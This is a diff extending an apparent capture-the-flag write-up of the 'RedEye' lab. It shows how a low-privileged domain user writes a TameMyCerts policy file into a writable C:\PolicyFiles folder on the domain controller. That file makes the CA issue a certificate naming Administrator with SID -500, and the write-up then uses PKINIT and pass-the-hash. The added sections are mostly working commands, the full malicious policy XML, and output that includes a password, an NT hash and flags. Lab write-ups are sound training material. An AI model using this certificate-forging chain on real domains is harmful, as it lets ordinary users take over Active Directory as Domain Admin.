@@ -6,7 +6,7 @@
 **Domain:** `airways.htb` — DC01 `192.168.100.1`, WKSTN01 `192.168.100.3`, GN01 `192.168.100.2`  
 **Starting point:** nothing (unauthenticated)
 
-RedEye is a Debian 13 host that runs GeoNetwork 4.4.11 and Rocket.Chat 8.8 next to a small raster-ingest pipeline, and it is the only door into `192.168.100.0/24`. The chain has three "password" problems:
+RedEye is a Debian 13 host that runs GeoNetwork 4.4.11 and Rocket.Chat 8.8 next to a small raster-ingest pipeline, and it is the only door into `192.168.100.0/24`. The chain has three "password" problems and a certificate authority that trusts its clients too much:
 
 1. Unauthenticated formatter upload in GeoNetwork → XSLT with Java extension calls → command execution as `geonetwork`.
 2. Filename injection into `raster2pgsql … | psql` in the raster-ingest unit → command execution as `gisops` → `gabby.t` in `/etc/airport-gis/notify.env`, valid on the domain too.
@@ -14,10 +14,13 @@ RedEye is a Debian 13 host that runs GeoNetwork 4.4.11 and Rocket.Chat 8.8 next 
 4. Rocket.Chat's unauthenticated Moleculer TCP bus → arbitrary settings → admin account → a direct message holding `isabel.o`'s password, flagged "change at next logon".
 5. `isabel.o` cannot log on until the password is changed; Kerberos kpasswd is a dead end on this DC, SAMR is not.
 6. `isabel.o` is a local administrator on WKSTN01 (user flag).
+7. `isabel.o` also has an RDP session on DC01, from which `C:\PolicyFiles\User.xml` (TameMyCerts policy) is written.
+8. A `User` certificate for `isabel.o` comes back naming `Administrator` with SID `-500` → PKINIT → Administrator NT hash (root flag).
 
 ## Flags
 
 - **User:** `5311ce7c5317827c44be22cd0cbecb5b`
+- **Root:** `2f3e824c002afab1dbad9c92990906a7`
 
 ## 1. Enumeration
 
@@ -245,4 +248,106 @@ The first attempt came back with `STATUS_PASSWORD_RESTRICTION`: the new password
 \\WKSTN01\C$\Users\Administrator\Desktop\user.txt
 5311ce7c5317827c44be22cd0cbecb5b
 ```
+
+## 9. DC01: the TameMyCerts policy file
+
+`isabel.o` is in `BUILTIN\Remote Desktop Users` and has an RDP session on DC01. It is not an administrative session: the terminal server ignores client-supplied shells (`/shell:…` in FreeRDP) and always starts `cmd.exe` running `sconfig`, the "Welcome to Windows Server 2022 Datacenter" menu. A stock headless client can neither see nor click that, and this Mac has no Accessibility permission for synthetic keystrokes, so the session was driven by hand:
+
+```bash
+sdl-freerdp /v:127.0.0.1:13389 '/u:AIRWAYS\Isabel.O' '/p:RedEye.Nova#2026x' \
+  /cert:ignore /drive:x,$PWD/rdp_share /gdi:sw /w:1024 /h:768 \
+  -clipboard -printer -smartcard -audio -microphone -wallpaper -aero
+```
+
+In the session: `15` (Exit to command line → PowerShell), then:
+
+```powershell
+copy \\tsclient\x\User.xml C:\PolicyFiles\User.xml
+```
+
+`rdp_share/loop.ps1` was then started from the same drive to get a command channel (`rdpjob.py` drops `run.cmd` and reads `out.txt`), which confirmed the file: `C:\PolicyFiles\User.xml`, 944 bytes, next to the immutable `GroupPolicy_Audit.xml`.
+
+### ADCS: the certificate that claims to be the Administrator
+
+ADCS is Microsoft's PKI: a certificate authority issues certificates based on templates, and the template defines who can enroll, the EKU and what goes into the certificate. PKINIT allows a certificate to be used for Kerberos logon, and the SID extension can carry the user's security identifier.
+
+The `AIRWAYS-DC01-CA` CA uses TameMyCerts.Policy, a third-party policy module that rewrites the SAN and adds custom extensions from an XML file per template. `PolicyDirectory` is `C:\PolicyFiles`, the scheme is `<TemplateName>.xml`, and the file is reloaded on every request, with no service restart.
+
+The ACL is the problem: `BUILTIN\Users` has `(CI)(AD)` and `(CI)(WD)`, which means it can create new files. Existing ones, such as `GroupPolicy_Audit.xml`, are immutable, which gives the false impression that the directory is protected. The `User` template can be requested by Domain Users and carries the client-authentication EKU.
+
+`User.xml` has two parts. The first clears the SAN the requester already sends: rules with `Value=""` and `Force=true` remove isabel's UPN and `rfc822Name`, and the next rule injects the Administrator UPN. The second adds the SID extension (`1.3.6.1.4.1.311.25.2`) with the DER for SID `-500`:
+
+```xml
+<CertificateRequestPolicy>
+  <OutboundSubjectAlternativeName>
+    <OutboundSubjectRule>
+      <Field>userPrincipalName</Field>
+      <Value></Value>
+      <Mandatory>false</Mandatory>
+      <Force>true</Force>
+    </OutboundSubjectRule>
+    <OutboundSubjectRule>
+      <Field>rfc822Name</Field>
+      <Value></Value>
+      <Mandatory>false</Mandatory>
+      <Force>true</Force>
+    </OutboundSubjectRule>
+    <OutboundSubjectRule>
+      <Field>userPrincipalName</Field>
+      <Value>Administrator@airways.htb</Value>
+      <Mandatory>true</Mandatory>
+      <Force>true</Force>
+    </OutboundSubjectRule>
+  </OutboundSubjectAlternativeName>
+  <CustomCertificateExtensions>
+    <CustomCertificateExtension>
+      <Oid>1.3.6.1.4.1.311.25.2</Oid>
+      <Value>MD2gOwYKKwYBBAGCNxkCAaAtBCtTLTEtNS0yMS04Mjk4MDg5MzYtMjczOTU4NDMwMi02NzAxNDIxODItNTAw</Value>
+    </CustomCertificateExtension>
+  </CustomCertificateExtensions>
+</CertificateRequestPolicy>
+```
+
+The blob is `SEQUENCE { [0] { OID 1.3.6.1.4.1.311.25.2, [0] { OCTET STRING "S-1-5-21-829808936-2739584302-670142182-500" } } }`, built from the `objectSid` read over LDAP. The base64 printed in the reference writeup decodes to `…-2739544302-…`, which is not this domain's SID; it was rebuilt rather than copied.
+
+## 10. Certificate, PKINIT and root flag
+
+The request is a normal enrollment as `isabel.o` for the `User` template (MS-ICPR over `\pipe\cert`). `certk.py` is a thin wrapper around certipy that routes sockets through the tunnel and applies the same clock shim:
+
+```bash
+.venv/bin/python certk.py req -u Isabel.O@airways.htb -p 'RedEye.Nova#2026x' \
+  -dc-ip 192.168.100.1 -target 192.168.100.1 -ca AIRWAYS-DC01-CA \
+  -template User -key-size 2048 -timeout 40 -out adm
+```
+
+```text
+[*] Successfully requested certificate
+[*] Request ID is 15
+[*] Got certificate with UPN 'Administrator@airways.htb'
+[*] Certificate object SID is 'S-1-5-21-829808936-2739584302-670142182-500'
+```
+
+The certificate belongs to isabel, but it says it is the Administrator. PKINIT believes the SID:
+
+```bash
+.venv/bin/python certk.py auth -pfx adm.pfx -username Administrator \
+  -domain airways.htb -dc-ip 192.168.100.1
+```
+
+```text
+[*] Using principal: administrator@airways.htb
+[*] Got TGT
+[*] Saved credential cache to 'administrator.ccache'
+[*] Got hash for 'administrator@airways.htb':
+    aad3b435b51404eeaad3b435b51404ee:c15cb8f78e8d2be4b3abefb3808844c2
+```
+
+The rest is pass-the-hash:
+
+```text
+\\DC01\C$\Users\Administrator\Desktop\root.txt
+2f3e824c002afab1dbad9c92990906a7
+```
+
+Domain Users to Domain Admin, with no CA restart and no interaction on the DC's side.
 
